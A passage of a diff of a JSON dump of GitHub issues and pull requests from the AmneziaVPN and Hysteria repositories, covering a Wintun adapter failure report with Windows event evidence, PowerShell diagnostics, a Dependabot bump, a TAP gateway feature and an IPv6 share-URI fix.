      "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3612#issuecomment-7995092691",
      "body": "An unkillable Session 0 process with open handles after `taskkill /F` usually means a thread is stuck in a pending kernel IRP on the virtual adapter driver (Wintun/WireGuard) or an NDIS filter above it. Next time it locks up, check `Get-NetAdapter -IncludeHidden | Where-Object { $_.InterfaceDescription -match 'Wintun|WireGuard|Amnezia' } | ft Name, Status, ifIndex` and try `Disable-NetAdapter -Name \"<adapter>\" -Confirm:$false` to see if tearing down the interface cancels the stuck IRP without rebooting. You can also check if another VPN or third-party AV/firewall filter is bound to the adapter. Does disabling the virtual adapter release `AmneziaVPN-service`, and are you running another VPN client or third-party security tool alongside it on build 26300?\r\n"
-    },
-    {
-     "id": 7981526030,
-     "issue": 3168,
-     "issue_title": "[Windows 11 25H2] AmneziaWG tunnel service fails to create Wintun adapter (error 3 / Code 31)",
-     "created_at": "2026-12-23T05:59:52Z",
-     "user": "Superfly76",
-     "url": "https://github.com/amnezia-vpn/amnezia-client/issues/3168#issuecomment-7981526030",
-     "body": "## Additional diagnostic evidence: Possible association with Xray → WireGuard/AmneziaWG protocol switching\n\nHi Amnezia team,\n\nFirst, thank you for your work on AmneziaVPN. I've been using Amnezia extensively across multiple devices and have generally found WireGuard and AmneziaWG to be very reliable on Windows.\n\nRecently, I experienced repeated connection failures consistent with this issue and #1564. A detailed investigation of historical Windows event logs has revealed a possible association with switching from Xray to WireGuard-family protocols.\n\nI'm sharing these findings in the hope that they might help identify a reproducible trigger.\n\n### Environment\n\n| Component | Version |\n|---|---|\n| Operating system | Windows 11 26H2 |\n| Windows build | 26300.10253 |\n| AmneziaVPN | 5.1.1.10 |\n| Wintun DLL | 0.14.1 |\n| Wintun driver | 0.14.0.0 |\n| Protocols used | WireGuard, AmneziaWG, Xray |\n| Server type | Self-hosted |\n\n### Description\n\nAfter switching between protocols, AmneziaVPN intermittently becomes unable to establish WireGuard or AmneziaWG connections.\n\nThe application transitions from **Connect → Connecting → Connect** without successfully establishing a tunnel.\n\nOnce this condition occurs, repeated connection attempts can fail across multiple previously working server configurations. Restarting Windows has restored connectivity without requiring changes to server configurations or VPN credentials.\n\nThe same servers remained accessible from another device during affected periods.\n\n### Key findings\n\nDuring a 48-hour period from December 21–23, 2026, Windows recorded:\n\n- 59 Wintun startup attempts.\n- 32 successful startups.\n- 27 failed startups.\n- Five distinct failure incidents containing 4, 3, 7, 4 and 9 consecutive failed attempts.\n\nAll 27 failed startups involved the same recurring Windows device identity. That identity also started successfully 22 times during the same period.\n\n### Protocol-switching correlation\n\nHistorical Windows device, network and service event records were examined between November 27 and December 23, 2026.\n\nThe following comparison excludes intervening reboots and repeated retries after failures.\n\n| Connection sequence | Successful | Failed | Failure rate |\n|---|---:|---:|---:|\n| Ordinary WireGuard-family reconnect | 12 | 0 | 0% |\n| Xray-style adapter → WireGuard-family → WireGuard-family | 3 | 5 | 62.5% |\n\nEven when restricting the ordinary reconnect comparison to December 22–23, all seven ordinary reconnects succeeded.\n\nProtocol families were inferred from adapter identities, network profiles and tunnel service installation events. Windows records did not reliably distinguish WireGuard from AmneziaWG or identify every selected profile.\n\n**The sample is limited to one Windows computer, and controlled reproduction remains outstanding.**\n\n### Potential reproduction sequence\n\n1. Establish an Xray connection.\n2. Disconnect Xray.\n3. Establish a WireGuard or AmneziaWG connection.\n4. Disconnect the successful WireGuard-family connection.\n5. Attempt another WireGuard or AmneziaWG connection.\n6. Observe whether Wintun initialization fails.\n\nAn important observation is that **the first WireGuard-family connection following Xray may succeed, with the failure occurring on the subsequent connection attempt.**\n\n### Windows event evidence\n\nAll 27 failed attempts produced a consistent error sequence.\n\n**Kernel-PnP**\n\n```text\nEvent ID: 411\nProblem Code: 31 (0x1F)\nProblem Status: 0xC00002F0\nSTATUS_OBJECTID_NOT_FOUND\n```\n\n**Service Control Manager**\n\n```text\nEvent ID: 7024\nService: Amnezia VPN (tunnel)\nService-specific error: 3\n```\n\nThe Service Control Manager error occurred approximately 14.88–14.92 seconds after the corresponding Kernel-PnP failure in each instance.\n\n### Adapter cleanup observations\n\nAn additional investigation identified a significant difference between temporary Xray-style adapters and the recurring WireGuard-family adapter.\n\nAcross ten observed temporary Xray-style adapters:\n\n- Device disappea"
     }
    ]
   },
   "apernet/hysteria": {
    "issues": [
+    {
+     "number": 1765,
+     "title": "chore(deps): bump github.com/libdns/gandi from 1.1.0 to 1.2.1",
+     "is_pr": true,
+     "state": "open",
+     "created_at": "2026-12-25T06:51:54Z",
+     "updated_at": "2026-12-25T06:51:55Z",
+     "user": "dependabot[bot]",
+     "url": "https://github.com/HyNetworks/hysteria/pull/1765",
+     "body": "Bumps [github.com/libdns/gandi](https://github.com/libdns/gandi) from 1.1.0 to 1.2.1.\n<details>\n<summary>Release notes</summary>\n<p><em>Sourced from <a href=\"https://github.com/libdns/gandi/releases\">github.com/libdns/gandi's releases</a>.</em></p>\n<blockquote>\n<h2>v1.2.1</h2>\n<ul>\n<li>Add Sharing-Id</li>\n</ul>\n<h2>v1.2.0</h2>\n<p>No release notes provided.</p>\n</blockquote>\n</details>\n<details>\n<summary>Commits</summary>\n<ul>\n<li><a href=\"https://github.com/libdns/gandi/commit/d90b02f9f10d20f9b1dfdb671595f3fef8e19d2f\"><code>d90b02f</code></a> Merge pull request <a href=\"https://redirect.github.com/libdns/gandi/issues/15\">#15</a> from bjorn/sharing-id-header</li>\n<li><a href=\"https://github.com/libdns/gandi/commit/34636b2d8caa0d523f67f52e1c52ae92b4e27cbc\"><code>34636b2</code></a> Merge pull request <a href=\"https://redirect.github.com/libdns/gandi/issues/17\">#17</a> from zazabe/fix-duplicated-records</li>\n<li><a href=\"https://github.com/libdns/gandi/commit/74c2e09e0c31092aa19cd9f29e32e8a192445485\"><code>74c2e09</code></a> Merge pull request <a href=\"https://redirect.github.com/libdns/gandi/issues/16\">#16</a> from zazabe/fix-get-records</li>\n<li><a href=\"https://github.com/libdns/gandi/commit/28186435c1e43fba4228ffdf40777f1933a2bb74\"><code>2818643</code></a> Refactor record handling: rename setRecord to appendRecord for clarity</li>\n<li><a href=\"https://github.com/libdns/gandi/commit/754695c67e887486b7166049ed715c2a285747e5\"><code>754695c</code></a> fix(GetRecords): return typed libdns records for libdns / caddy-dynamicdns</li>\n<li><a href=\"https://github.com/libdns/gandi/commit/37d82ec58e785ee0e6e7162e8e3dbac5d77b834f\"><code>37d82ec</code></a> Add SharingId for the X-Gandi-Sharing-Id header</li>\n<li>See full diff in <a href=\"https://github.com/libdns/gandi/compare/v1.1.0...v1.2.1\">compare view</a></li>\n</ul>\n</details>\n<br />\n\n\n[![Dependabot compatibility score](https://dependabot-badges.githubapp.com/badges/compatibility_score?dependency-name=github.com/libdns/gandi&package-manager=go_modules&previous-version=1.1.0&new-version=1.2.1)](https://docs.github.com/en/github/managing-security-vulnerabilities/about-dependabot-security-updates#about-compatibility-scores)\n\nDependabot will resolve any conflicts with this PR as long as you don't alter it yourself. You can also trigger a rebase manually by commenting `@dependabot rebase`.\n\n[//]: # (dependabot-automerge-start)\n[//]: # (dependabot-automerge-end)\n\n---\n\n<details>\n<summary>Dependabot commands and options</summary>\n<br />\n\nYou can trigger Dependabot actions by commenting on this PR:\n- `@dependabot rebase` will rebase this PR\n- `@dependabot recreate` will recreate this PR, overwriting any edits that have been made to it\n- `@dependabot show <dependency name> ignore conditions` will show all of the ignore conditions of the specified dependency\n- `@dependabot ignore this major version` will close this PR and stop Dependabot creating any more for this major version (unless you reopen the PR or upgrade to it yourself)\n- `@dependabot ignore this minor version` will close this PR and stop Dependabot creating any more for this minor version (unless you reopen the PR or upgrade to it yourself)\n- `@dependabot ignore this dependency` will close this PR and stop Dependabot creating any more for this dependency (unless you reopen the PR or upgrade to it yourself)\n\n\n</details>"
+    },
     {
      "number": 1753,
      "title": "chore(deps): bump github.com/database64128/tfo-go/v2 from 2.3.3 to 2.4.2",
@@ -1611,17 +1736,6 @@
      "user": "Edgaru089",
      "url": "https://github.com/HyNetworks/hysteria/pull/1763",
      "body": "Hello everyone, when I was deploying Hysteria on my home router, I was awestruck by how fiddly routing data from other devices on the same LAN into TPROXY or TUN is involving fwmark-based redirect wizardry. Can't even do those cleanly on my OpenWrt box.\r\n\r\nThis patch adds a new client mode that creates a TAP device and emulates a gateway on the other side, doing NAT on traffic from attached devices. Clients on the same network can simply use this virtual gateway as their default gateway, and Hysteria terminates their TCP/UDP data flows and relays them through the proxy.\r\n\r\nAttach this TAP device to a L2 bridge, bring your own DHCP server on the same segment (remember your options 3 router and 6 DNS server. maybe an integrated one can be added later), and connected clients can do DHCP and automagically have all their TCP/UDP traffic routed through Hysteria with no further configuration. As a added bonus, this patch also does port forwarding on the virtual gateway IP by emulating listeners.\r\n\r\nSample configuration section looks like:\r\n```yaml\r\ntap:\r\n  name: \"tap_hy0\"\r\n  mtu: 1400\r\n  timeout: 2m\r\n  gateway:\r\n    ipv4: 10.0.2.1\r\n    prefixLength: 24\r\n  tcpForwarding:\r\n    - listen: 10.0.2.1:53\r\n      remote: 127.0.0.1:53\r\n  udpForwarding:\r\n    - listen: 10.0.2.1:53\r\n      remote: 127.0.0.1:53\r\n      timeout: 1m\r\n```\r\nThis creates a virtual gateway on 10.0.2.1/24, and also forwards 10.0.2.1:53 TCP and UDP onto 127.0.0.1 (localhost) on the server, where presumably a DNS server resides. the 2m is the timeout for NAT UDP sessions, and the 1m is the timeout for UDP sessions on the port forward.\r\n\r\nCurrently this feature is Linux only. Windows and Mac most definitely don't have anything like L2 TAP out of the box, FreeBSD support is probably doable."
-    },
-    {
-     "number": 1762,
-     "title": "fix(client): bracket a bare IPv6 server address in the share URI",
-     "is_pr": true,
-     "state": "open",
-     "created_at": "2026-12-23T08:00:04Z",
-     "updated_at": "2026-12-23T08:00:04Z",
-     "user": "farisbasha",
-     "url": "https://github.com/HyNetworks/hysteria/pull/1762",
-     "body": "The client accepts a bare IPv6 address as `server` (e.g. `server: \"2001:db8::1\"`, dialed on the default port 443). `clientConfig.URI()`, used by `hysteria share` and the deprecated `--qr` flag, copies `server` into the URL host unchanged, so the share URI comes out as\n\n```\nhysteria2://pw@2001:db8::1/\n```\n\nAn IPv6 literal in a URI has to be in brackets (RFC 3986), and without them a URL parser takes the last group as the port. With Go's `net/url`, the URIs that `URI()` produces on `master` give:\n\n| `server` | URI | `Hostname()` | `Port()` |\n|---|---|---|---|\n| `2001:db8::1` | `hysteria2://pw@2001:db8::1/` | `2001:db8:` | `1` |\n| `2001:db8::1:443` | `hysteria2://pw@2001:db8::1:443/` | `2001:db8::1` | `443` |\n| `::1` | `hysteria2://pw@::1/` | `:` | `1` |\n\nThe second row is a valid address that ends up pointing at a different host. Hysteria's own `parseURI` still reads these back correctly because it only looks at `u.Host`. From reading the code, not run: other apps that import the share link and split host and port with a standard URL parser get a wrong address or port.\n\n### Fix\n\n`URI()` now puts brackets around `server` when it is a bare IPv6 address (`net.ParseIP` succeeds and it contains a `:`). Host names, IPv4 addresses, `host:port`, already bracketed addresses and port-hopping servers are left as they were. When the new URI is read back, `parseURI` gives `[2001:db8::1]`, which `parseServerAddrString` already resolves to `[2001:db8::1]:443`.\n\n### Tests\n\nNew `TestClientConfigURIBareIPv6` in `app/cmd/client_test.go` for `2001:db8::1`, `2001:db8::1:443`, `::1` and `::ffff:192.0.2.1`. It checks the URI, that `url.Parse` gives back the same host and no port, and that `parseURI` followed by `parseServerAddrString` gives the same dial address as the original `server`.\n\nOn a Linux server (Go 1.27.4): all four cases fail on `master` and pass with the fix. `go test ./cmd/` in `app` passes, including the existing `TestClientConfigURI`. `go vet ./cmd/` is clean and `gofumpt -l -extra app/cmd/` prints nothing.\n"
     }
    ],
    "comments": [
